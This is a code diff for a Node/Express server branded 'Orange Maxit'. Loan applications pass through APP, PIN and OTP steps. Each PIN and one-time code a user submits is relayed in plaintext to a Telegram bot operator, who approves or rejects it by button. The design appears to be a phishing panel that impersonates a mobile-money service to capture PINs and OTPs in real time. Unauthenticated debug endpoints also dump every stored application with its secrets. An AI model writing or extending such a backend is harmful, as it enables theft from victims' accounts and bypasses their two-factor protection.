@@ -765,3 +765,209 @@ app.post('/api/telegram-webhook', async (req, res) => {
 
             if (text === '/refresh ' || text.startsWith('/refresh ')) {
                 const id = text.replace('/refresh ', '').trim();
+                const app = applications[id];
+                if (!app) {
+                    await sendTelegramMessage(`❌ Not found: <code>${esc(id)}</code>`);
+                    return res.sendStatus(200);
+                }
+
+                let step = 'app';
+                if (app.appStatus === 'approved' && app.pinStatus === 'pending') step = 'pin';
+                else if (app.pinStatus === 'approved' && app.otpStatus === 'pending') step = 'otp';
+
+                const ref = getOrCreateRef(id);
+                let message, buttons;
+                if (step === 'app') {
+                    message = `🔄 <b>APP step (refresh)</b>\n🆔 <code>${esc(id)}</code>\n💰 $${esc(app.loanAmount)} / ${esc(app.loanDuration)}d\n📌 <b>${esc(app.appStatus)}</b>`;
+                    buttons = [[{ text: '✅ YES', callback_data: `A|Y|${ref}` }, { text: '❌ NO', callback_data: `A|N|${ref}` }]];
+                } else if (step === 'pin') {
+                    message = `🔄 <b>PIN step (refresh)</b>\n🆔 <code>${esc(id)}</code>\n🔢 <b>${esc(app.pin || '—')}</b>\n📌 <b>${esc(app.pinStatus)}</b>`;
+                    buttons = [[{ text: '✅ YES', callback_data: `P|Y|${ref}` }, { text: '❌ NO', callback_data: `P|N|${ref}` }]];
+                } else {
+                    message = `🔄 <b>OTP step (refresh)</b>\n🆔 <code>${esc(id)}</code>\n🔑 <b>${esc(app.otp || '—')}</b>\n📌 <b>${esc(app.otpStatus)}</b>`;
+                    buttons = [[{ text: '✅ YES', callback_data: `O|Y|${ref}` }, { text: '❌ NO', callback_data: `O|N|${ref}` }]];
+                }
+                const result = await sendTelegramMessage(message, buttons);
+                app.telegramMessages = app.telegramMessages || {};
+                app.telegramMessages[step] = result?.result?.message_id || null;
+                return res.sendStatus(200);
+            }
+
+            if (text.startsWith('/reset ')) {
+                const parts = text.replace('/reset ', '').trim().split(/\s+/);
+                const [id, step] = parts;
+                const app = applications[id];
+                if (!app) {
+                    await sendTelegramMessage(`❌ Not found: <code>${esc(id)}</code>`);
+                } else if (!['app', 'pin', 'otp'].includes(step)) {
+                    await sendTelegramMessage('Usage: /reset &lt;id&gt; &lt;app|pin|otp&gt;');
+                } else {
+                    if (step === 'app') app.appStatus = 'pending';
+                    else if (step === 'pin') { app.pinStatus = 'pending'; app.pinAttempts = 0; app.pinBlockedUntil = null; }
+                    else app.otpStatus = 'pending';
+                    app.updatedAt = new Date().toISOString();
+                    saveApplications();
+                    await sendTelegramMessage(`♻️ Reset <b>${esc(step)}</b> for <code>${esc(id)}</code> to pending.`);
+                }
+                return res.sendStatus(200);
+            }
+
+            if (text === '/help' || text === '/start') {
+                await sendTelegramMessage(
+                    `🤖 <b>ORANGE MAXIT BOT – AVAILABLE COMMANDS</b>\n` +
+                    `━━━━━━━━━━━━━━━━━━━━━━\n` +
+                    `📊 /stats — Application statistics\n` +
+                    `📋 /list — Last 10 applications\n` +
+                    `🔍 /search [ID] — Find specific application\n` +
+                    `🗑️ /delete [ID] — Delete an application\n` +
+                    `🧹 /clear — Clear ALL applications\n` +
+                    `🔄 /refresh [ID] — Resend current step\n` +
+                    `♻️ /reset [ID] [app|pin|otp] — Reset step\n` +
+                    `📌 /status — Check bot status\n` +
+                    `❓ /help — Show this menu`
+                );
+                return res.sendStatus(200);
+            }
+
+            if (text.startsWith('/')) {
+                await sendTelegramMessage(`❌ Unknown command. Type /help to see available commands.`);
+                return res.sendStatus(200);
+            }
+        }
+
+        // ─── Callback buttons ───
+        if (req.body.callback_query) {
+            const query = req.body.callback_query;
+            console.log('🔘 Callback query:', query.data);
+
+            const parts = (query.data || '').split('|');
+            if (parts.length !== 3) {
+                await answerCallback(query.id, '⚠️ Invalid data');
+                return res.sendStatus(200);
+            }
+
+            const [stepCode, actionCode, ref] = parts;
+            const stepMap = { A: 'APP', P: 'PIN', O: 'OTP' };
+            const s = stepMap[stepCode];
+            const a = actionCode === 'Y' ? 'YES' : 'NO';
+
+            const appId = appRefs[ref];
+            const app = applications[appId];
+            if (!app) {
+                await answerCallback(query.id, '⚠️ Application expired or not found');
+                return res.sendStatus(200);
+            }
+
+            const currentStatus =
+                s === 'APP' ? app.appStatus :
+                s === 'PIN' ? app.pinStatus :
+                app.otpStatus;
+
+            const stepKey = s.toLowerCase();
+            const msgId = (app.telegramMessages || {})[stepKey];
+
+            if (currentStatus !== 'pending') {
+                await answerCallback(query.id, `Already decided: ${currentStatus.toUpperCase()}`);
+                await editTelegramMessage(
+                    msgId,
+                    `ℹ️ <b>${s} step</b>\n🆔 <code>${esc(appId)}</code>\nAlready handled: <b>${esc(currentStatus.toUpperCase())}</b>`
+                );
+                return res.sendStatus(200);
+            }
+
+            if (a === 'NO') {
+                rejectionHistory[appId] = {
+                    step: s,
+                    timestamp: new Date().toISOString(),
+                    previousStatus: currentStatus
+                };
+                saveRejectionHistory();
+            }
+
+            if (s === 'APP') {
+                app.appStatus = a === 'YES' ? 'approved' : 'rejected';
+            } else if (s === 'PIN') {
+                if (a === 'YES') {
+                    app.pinStatus = 'approved';
+                } else {
+                    app.pinAttempts = (app.pinAttempts || 0) + 1;
+                    if (app.pinAttempts >= app.maxPinAttempts) {
+                        app.pinStatus = 'blocked';
+                        app.pinBlockedUntil = new Date(Date.now() + 5 * 60 * 1000).toISOString();
+                    } else {
+                        app.pinStatus = 'rejected';
+                    }
+                }
+            } else if (s === 'OTP') {
+                app.otpStatus = a === 'YES' ? 'approved' : 'rejected';
+            }
+
+            app.updatedAt = new Date().toISOString();
+            saveApplications();
+
+            await answerCallback(query.id, `✅ ${a === 'YES' ? 'Approved' : 'Rejected'}!`);
+
+            const statusText = {
+                APP: `App: ${app.appStatus}`,
+                PIN: `PIN: ${app.pinStatus}${app.pinStatus === 'rejected' ? ` (${app.pinAttempts}/${app.maxPinAttempts})` : ''}`,
+                OTP: `OTP: ${app.otpStatus}`
+            }[s];
+
+            await editTelegramMessage(
+                msgId,
+                `📋 <b>${s} step decided</b>\n🆔 <code>${esc(appId)}</code>\nAction: <b>${a}</b>\nStatus: <b>${esc(statusText)}</b>`
+            );
+
+            await sendTelegramMessage(
+                `📌 <b>Orange Maxit Status Update</b>\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 <code>${esc(appId)}</code>\n📋 Step: ${s}\n📌 Status: <b>${esc(statusText)}</b>`
+            );
+
+            return res.sendStatus(200);
+        }
+
+        res.sendStatus(200);
+    } catch (error) {
+        console.error('❌ Webhook error:', error);
+        res.sendStatus(500);
+    }
+});
+
+// ─── Debug Endpoints ───
+app.get('/api/debug/applications', (req, res) => {
+    res.json({
+        service: 'orangemaxit',
+        total: Object.keys(applications).length,
+        applications,
+        rejections: rejectionHistory,
+        dataFile: fs.existsSync(DATA_FILE) ? 'exists' : 'not found'
+    });
+});
+
+app.get('/api/debug/application/:id', (req, res) => {
+    const app = applications[req.params.id];
+    if (!app) return res.status(404).json({ error: 'Application not found' });
+    res.json(app);
+});
+
+app.get('/api/debug/backup', (req, res) => {
+    try {
+        const backupFile = path.join(DATA_DIR, `applications_backup_${Date.now()}.json`);
+        const data = { applications, rejectionHistory, appRefs, timestamp: new Date().toISOString() };
+        fs.writeFileSync(backupFile, JSON.stringify(data, null, 2));
+        res.json({ ok: true, message: 'Backup created', file: backupFile });
+    } catch (error) {
+        res.status(500).json({ ok: false, error: error.message });
+    }
+});
+
+// ─── Serve Frontend ───
+app.get('*', (req, res) => {
+    res.sendFile(path.join(__dirname, '../frontend', 'index.html'));
+});
+
+app.listen(PORT, () => {
+    console.log(`🟠 Orange Maxit server running on port ${PORT}`);
+    console.log(`📁 Serving frontend from: ${path.join(__dirname, '../frontend')}`);
+    console.log(`💾 Data directory: ${DATA_DIR}`);
+    console.log(`🔗 Visit: http://localhost:${PORT}`);
+});
